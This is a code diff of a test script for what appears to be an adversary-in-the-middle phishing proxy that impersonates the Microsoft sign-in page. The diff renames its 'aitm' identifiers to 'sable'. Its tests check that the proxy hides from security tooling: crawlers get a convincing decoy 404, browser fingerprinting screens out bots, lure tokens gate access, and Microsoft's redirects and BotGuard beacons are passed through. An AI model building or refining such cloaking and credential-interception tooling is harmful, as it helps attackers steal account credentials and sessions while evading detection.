@@ -97,7 +97,7 @@ cloakLive.log = (t, d) => {
 
 const doc = {
   name: 'microsoft',
-  base_domain: 'aitm.test',
+  base_domain: 'sable.test',
   proxy_hosts: [
     { orig_sub: 'login', domain: 'microsoftonline.com', phish_sub: 'login', landing: '/common/login' }
   ],
@@ -123,7 +123,7 @@ const server = new ProxyServer({
 await server.start();
 
 const caPem = path.join(certDir, 'ca.pem');
-const base = ['--resolve', 'login.aitm.test:18445:127.0.0.1', '--cacert', caPem, '--ssl-no-revoke',
+const base = ['--resolve', 'login.sable.test:18445:127.0.0.1', '--cacert', caPem, '--ssl-no-revoke',
   '--silent', '--show-error', '--max-time', '60'];
 
 const tmp = path.join(ROOT, '.tmp');
@@ -131,7 +131,7 @@ fs.mkdirSync(tmp, { recursive: true });
 
 // 4a. crawler UA -> decoy 404
 const botHit = await curl([...base, '-A', CRAWLER_UA, '-o', path.join(tmp, 'bot.html'), '-w', '%{http_code}',
-  'https://login.aitm.test:18445/?l=' + lureToken]);
+  'https://login.sable.test:18445/?l=' + lureToken]);
 if (botHit.out.trim() !== '404') fail(`crawler UA got ${botHit.out.trim()}, expected 404`);
 const botBody = fs.readFileSync(path.join(tmp, 'bot.html'), 'utf8');
 if (/phishing|suspicious|blocked/i.test(botBody)) fail('decoy page gives away that it is a decoy');
@@ -140,19 +140,19 @@ if (!/could not find the page/i.test(botBody)) fail('decoy page does not read li
 // 4b. browser UA without the challenge cookie -> 302 to self + challenge cookie
 const challenge = await curl([...base, '-A', BROWSER_UA, '-D', path.join(tmp, 'c1.txt'), '-o', 'NUL', '-w', '%{http_code}',
   '-c', path.join(tmp, 'cj.txt'),
-  'https://login.aitm.test:18445/?l=' + lureToken]);
+  'https://login.sable.test:18445/?l=' + lureToken]);
 if (challenge.out.trim() !== '302') fail(`first browser hit got ${challenge.out.trim()}, expected 302`);
 const c1 = fs.readFileSync(path.join(tmp, 'c1.txt'), 'utf8');
-if (!/__aitm_chal=/.test(c1)) fail('challenge cookie not issued');
+if (!/__sable_chal=/.test(c1)) fail('challenge cookie not issued');
 if (!/^location: \/\?l=/im.test(c1)) fail('challenge did not redirect to self');
 
 // 4c. with challenge cookie but no fingerprint -> fingerprint page
 const fpPage = await curl([...base, '-A', BROWSER_UA, '-b', path.join(tmp, 'cj.txt'), '-o', path.join(tmp, 'fp.html'),
-  '-w', '%{http_code}', 'https://login.aitm.test:18445/?l=' + lureToken]);
+  '-w', '%{http_code}', 'https://login.sable.test:18445/?l=' + lureToken]);
 if (fpPage.out.trim() !== '200') fail(`fingerprint page returned ${fpPage.out.trim()}`);
 const fpBody = fs.readFileSync(path.join(tmp, 'fp.html'), 'utf8');
 if (!/Checking your browser/.test(fpBody)) fail('fingerprint page body missing');
-if (!/\.aitm\/fp/.test(fpBody)) fail('fingerprint page does not post to the proxy endpoint');
+if (!/\.sable\/fp/.test(fpBody)) fail('fingerprint page does not post to the proxy endpoint');
 
 const nonce = /nonce:\s*"([^"]+)"/.exec(fpBody)[1];
 if (!verifySigned('live-secret', nonce)) fail('fingerprint nonce is not signed by the proxy');
@@ -175,24 +175,24 @@ const botFp = JSON.stringify({
 const fpPost = await curl([...base, '-A', BROWSER_UA, '-b', path.join(tmp, 'cj.txt'),
   '-H', 'Content-Type: application/json', '-X', 'POST',
   '--data', botFp, '-o', 'NUL', '-w', '%{http_code}', '-D', path.join(tmp, 'fp1.txt'),
-  'https://login.aitm.test:18445/.aitm/fp']);
+  'https://login.sable.test:18445/.sable/fp']);
 if (fpPost.out.trim() !== '204') fail(`fingerprint post returned ${fpPost.out.trim()}`);
-const fpCookie1 = /__aitm_fp=([^;\s]+)/.exec(fs.readFileSync(path.join(tmp, 'fp1.txt'), 'utf8'));
+const fpCookie1 = /__sable_fp=([^;\s]+)/.exec(fs.readFileSync(path.join(tmp, 'fp1.txt'), 'utf8'));
 if (!fpCookie1) fail('fingerprint cookie was not set');
 
 // 4e. bot fingerprint on the next page hit -> decoy
 const afterBot = await curl([...base, '-A', BROWSER_UA, '-b', path.join(tmp, 'cj.txt'),
-  '-b', `__aitm_fp=${fpCookie1[1]}`, '-o', 'NUL', '-w', '%{http_code}',
-  'https://login.aitm.test:18445/?l=' + lureToken]);
+  '-b', `__sable_fp=${fpCookie1[1]}`, '-o', 'NUL', '-w', '%{http_code}',
+  'https://login.sable.test:18445/?l=' + lureToken]);
 if (afterBot.out.trim() !== '404') fail(`bot fingerprint got ${afterBot.out.trim()} after challenge, expected 404`);
 
 // 4f. a human fingerprint + the same challenge cookie -> proxied page
 const fresh = await curl([...base, '-A', BROWSER_UA, '-c', path.join(tmp, 'cj2.txt'), '-o', 'NUL', '-w', '%{http_code}',
-  'https://login.aitm.test:18445/?l=' + lureToken]);
+  'https://login.sable.test:18445/?l=' + lureToken]);
 if (fresh.out.trim() !== '302') fail('fresh session did not get a challenge');
 
 const fp2 = await curl([...base, '-A', BROWSER_UA, '-b', path.join(tmp, 'cj2.txt'), '-o', path.join(tmp, 'fp2.html'),
-  '-w', '%{http_code}', 'https://login.aitm.test:18445/?l=' + lureToken]);
+  '-w', '%{http_code}', 'https://login.sable.test:18445/?l=' + lureToken]);
 if (fp2.out.trim() !== '200') fail('second fingerprint page failed');
 const nonce2 = /nonce:\s*"([^"]+)"/.exec(fs.readFileSync(path.join(tmp, 'fp2.html'), 'utf8'))[1];
 
@@ -213,13 +213,13 @@ const humanFp = JSON.stringify({
 const fpPost2 = await curl([...base, '-A', BROWSER_UA, '-b', path.join(tmp, 'cj2.txt'),
   '-H', 'Content-Type: application/json', '-X', 'POST',
   '--data', humanFp, '-o', 'NUL', '-w', '%{http_code}', '-D', path.join(tmp, 'fp2h.txt'),
-  'https://login.aitm.test:18445/.aitm/fp']);
+  'https://login.sable.test:18445/.sable/fp']);
 if (fpPost2.out.trim() !== '204') fail(`human fingerprint post returned ${fpPost2.out.trim()}`);
-const fpCookie2 = /__aitm_fp=([^;\s]+)/.exec(fs.readFileSync(path.join(tmp, 'fp2h.txt'), 'utf8'));
+const fpCookie2 = /__sable_fp=([^;\s]+)/.exec(fs.readFileSync(path.join(tmp, 'fp2h.txt'), 'utf8'));
 
 const through = await curl([...base, '-A', BROWSER_UA, '-b', path.join(tmp, 'cj2.txt'),
-  '-b', `__aitm_fp=${fpCookie2[1]}`, '-o', path.join(tmp, 'real.html'), '-w', '%{http_code}',
-  'https://login.aitm.test:18445/?l=' + lureToken]);
+  '-b', `__sable_fp=${fpCookie2[1]}`, '-o', path.join(tmp, 'real.html'), '-w', '%{http_code}',
+  'https://login.sable.test:18445/?l=' + lureToken]);
 if (through.out.trim() !== '200') fail(`human fingerprint got ${through.out.trim()}, expected 200`);
 const realBody = fs.readFileSync(path.join(tmp, 'real.html'), 'utf8');
 // M365 serves either the interactive sign-in form or a JS "Redirecting"
@@ -233,8 +233,8 @@ if (!/Sign in|loginfmt|Redirecting|Microsoft/i.test(realBody)) fail('proxied pag
 //     token and no referer must now PASS — this is the behaviour that makes
 //     Microsoft's redirect chain survivable.
 const direct = await curl([...base, '-A', BROWSER_UA, '-b', path.join(tmp, 'cj2.txt'),
-  '-b', `__aitm_fp=${fpCookie2[1]}`, '-o', path.join(tmp, 'direct.html'), '-w', '%{http_code}',
-  'https://login.aitm.test:18445/']);
+  '-b', `__sable_fp=${fpCookie2[1]}`, '-o', path.join(tmp, 'direct.html'), '-w', '%{http_code}',
+  'https://login.sable.test:18445/']);
 if (direct.out.trim() !== '200') fail(`already-lured direct hit got ${direct.out.trim()}, expected 200`);
 if (/could not find the page/i.test(fs.readFileSync(path.join(tmp, 'direct.html'), 'utf8'))) {
   fail('already-lured session was served a decoy');
@@ -258,21 +258,21 @@ const freshFlow = async (urlForFp, finalUrl) => {
   });
   const fpPost = await curl([...base, '-A', BROWSER_UA, '-b', jarFile,
     '-H', 'Content-Type: application/json', '-X', 'POST', '--data', body, '-o', 'NUL', '-w', '%{http_code}',
-    '-D', path.join(tmp, 'fresh-fp.txt'), 'https://login.aitm.test:18445/.aitm/fp']);
+    '-D', path.join(tmp, 'fresh-fp.txt'), 'https://login.sable.test:18445/.sable/fp']);
   if (fpPost.out.trim() !== '204') fail(`fresh fingerprint post returned ${fpPost.out.trim()}`);
-  const fpc = /__aitm_fp=([^;\s]+)/.exec(fs.readFileSync(path.join(tmp, 'fresh-fp.txt'), 'utf8'));
-  return curl([...base, '-A', BROWSER_UA, '-b', jarFile, '-b', `__aitm_fp=${fpc[1]}`,
+  const fpc = /__sable_fp=([^;\s]+)/.exec(fs.readFileSync(path.join(tmp, 'fresh-fp.txt'), 'utf8'));
+  return curl([...base, '-A', BROWSER_UA, '-b', jarFile, '-b', `__sable_fp=${fpc[1]}`,
     '-o', 'NUL', '-w', '%{http_code}', finalUrl]);
 };
-const freshDirect = await freshFlow('https://login.aitm.test:18445/', 'https://login.aitm.test:18445/');
+const freshDirect = await freshFlow('https://login.sable.test:18445/', 'https://login.sable.test:18445/');
 if (freshDirect.out.trim() !== '404') fail(`fresh direct hit got ${freshDirect.out.trim()}, expected 404`);
 
 // 4h2. the same fresh path, but the first hit carries a lure token -> 200
-const freshLured = await freshFlow(`https://login.aitm.test:18445/?l=${lureToken}`, `https://login.aitm.test:18445/?l=${lureToken}`);
+const freshLured = await freshFlow(`https://login.sable.test:18445/?l=${lureToken}`, `https://login.sable.test:18445/?l=${lureToken}`);
 if (freshLured.out.trim() !== '200') fail(`fresh lured hit got ${freshLured.out.trim()}, expected 200`);
 
 // 4h3. an unknown token on a fresh session -> decoy
-const badLure = await freshFlow('https://login.aitm.test:18445/?l=notarealtoken', 'https://login.aitm.test:18445/?l=notarealtoken');
+const badLure = await freshFlow('https://login.sable.test:18445/?l=notarealtoken', 'https://login.sable.test:18445/?l=notarealtoken');
 if (badLure.out.trim() !== '404') fail(`unknown lure got ${badLure.out.trim()}, expected 404`);
 
 // 4i. rate limit kicks in for a distinct IP bucket
@@ -325,8 +325,8 @@ const bgReq = (method, path, headers = {}, body) => new Promise((resolve) => {
 
 const bgBeacon = (sessionId, payload) => {
   const body = JSON.stringify(payload);
-  return bgReq('POST', '/.aitm/botguard', {
-    cookie: `__aitm_sid=${sessionId}`,
+  return bgReq('POST', '/.sable/botguard', {
+    cookie: `__sable_sid=${sessionId}`,
     'content-type': 'application/json',
     'content-length': Buffer.byteLength(body)
   }, body);
@@ -335,7 +335,7 @@ const bgBeacon = (sessionId, payload) => {
 // Prime a session so the beacon and the auth request share one id.
 await bgReq('GET', '/');
 const bgSession = 'bgsession00000001';
-const bgCookie = `__aitm_sid=${bgSession}`;
+const bgCookie = `__sable_sid=${bgSession}`;
 
 // The page reports the BotGuard frame is present.
 const seen = await bgBeacon(bgSession, { phase: 'seen', url: '/' });
@@ -372,7 +372,7 @@ if (afterResolve.some((r) => r.botguard)) {
 const stuckSession = 'bgstuck0000000001';
 await bgBeacon(stuckSession, { phase: 'seen' });
 const markStuck = bgRecords.length;
-const stuck = await bgReq('GET', '/signin/v2/identifier', { cookie: `__aitm_sid=${stuckSession}` });
+const stuck = await bgReq('GET', '/signin/v2/identifier', { cookie: `__sable_sid=${stuckSession}` });
 if (stuck.status !== 502) fail(`stuck-session request returned ${stuck.status}`);
 const stuckRec = bgRecords
   .slice(markStuck)
